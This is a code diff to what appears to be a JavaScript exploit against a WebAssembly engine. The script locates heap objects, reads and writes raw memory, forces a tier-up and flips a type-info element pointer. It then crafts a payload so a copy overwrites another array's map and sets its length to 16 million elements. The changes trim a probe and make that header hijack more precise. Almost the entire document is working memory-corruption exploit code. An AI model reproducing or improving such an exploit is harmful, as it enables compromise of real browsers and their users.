@@ -69,14 +69,12 @@ const B = x.alloc_u8(LEN_B);
 const S = x.alloc_u8(LEN_S);
 const T = x.alloc_u8(LEN_T);
 const refProbe = x.alloc_ref(1);
-const src2 = x.alloc_u8(LEN_X);
-const A2 = x.alloc_u8(LEN_X);
 
 const oSrc = off(src), oA = off(A), oB = off(B), oS = off(S), oT = off(T);
-const oR = off(refProbe), oS2 = off(src2), oA2 = off(A2);
+const oR = off(refProbe);
 function dump(o, k) { let s = ''; for (let i = 0; i < k; i += 4) s += r32(o + i) + ' '; return s.trim(); }
 print('LAYOUT src=' + oSrc + ' A=' + oA + ' B=' + oB + ' S=' + oS + ' T=' + oT +
-      ' ref=' + oR + ' A2=' + oA2);
+      ' ref=' + oR);
 print('FIELDS A=[' + dump(oA, 16) + '] B=[' + dump(oB, 16) + ']');
 
 // Geometry from behaviour: element area start and raw int32 length field.
@@ -112,16 +110,20 @@ const ti = r32(mapA + 0x14 - 1);
 const oldElem = r32(ti + 0x8 - 1);
 print('META refElem=' + refElem + ' oldElem=' + oldElem + ' ti=' + ti);
 
-// Craft: keep B's Map, keep every copied slot a valid tagged value.
+// Craft: keep B's Map, keep every copied slot a valid tagged value. The whole
+// source payload is zeroed first so no slot can hold a non-canonical pointer.
 const kHuge = 0x01000000;            // 16 Mi elements
 const hugeLen = kHuge;               // length is a raw int32
 function put32(at, v) {
   for (let i = 0; i < 4; i++) x.set_u8(src, at + i, (v >>> (8 * i)) & 0xff);
 }
-for (let i = 0; i < target + 16; i++) x.set_u8(src, i, 0);
+for (let i = 0; i < LEN_SRC; i++) x.set_u8(src, i, 0);
 put32(target, mapB);
 put32(target + lenField, hugeLen);
-print('CRAFT target=' + target + ' mapB=' + mapB + ' huge=' + hugeLen);
+// 4 bytes per element must cover B's whole header, so keep the span minimal.
+const n = Math.max(21, Math.ceil((target + lenField + 4) / 4) + 1);
+print('CRAFT target=' + target + ' mapB=' + mapB + ' huge=' + hugeLen +
+      ' n=' + n + ' span=' + (4 * n));
 
 %WasmTierUpFunction(x.copy_u8);
 print('TIERUP ok');
@@ -130,14 +132,8 @@ print('TIERUP ok');
 w32(ti + 0x8 - 1, refElem);
 print('FLIPPED');
 
-// Small-span probe on the two extra arrays: 21 elements must span 84 bytes.
-x.copy_u8(A2, 0, src2, 0, 21);
-let span2 = 0;
-while (span2 < 400 && r8(oA2 + header + span2) === 0) span2++;
-print('SMALL_SPAN_PROBE a2len=' + x.len_u8(A2) + ' mapOk=' + (r32(oA2) === mapA));
-
-// Targeted hijack: 64 elements span 256 bytes, covering B's header.
-x.copy_u8(A, 0, src, 0, LEN_A);
+// Targeted hijack: the reference path spans 4 * n bytes, covering B's header.
+x.copy_u8(A, 0, src, 0, n);
 print('AFTER B=[' + dump(oB, 16) + '] mapOk=' + (r32(oB) === mapB) +
       ' lenOk=' + (r32(oB + lenField) === hugeLen));
 if (r32(oB) !== mapB || r32(oB + lenField) !== hugeLen) {
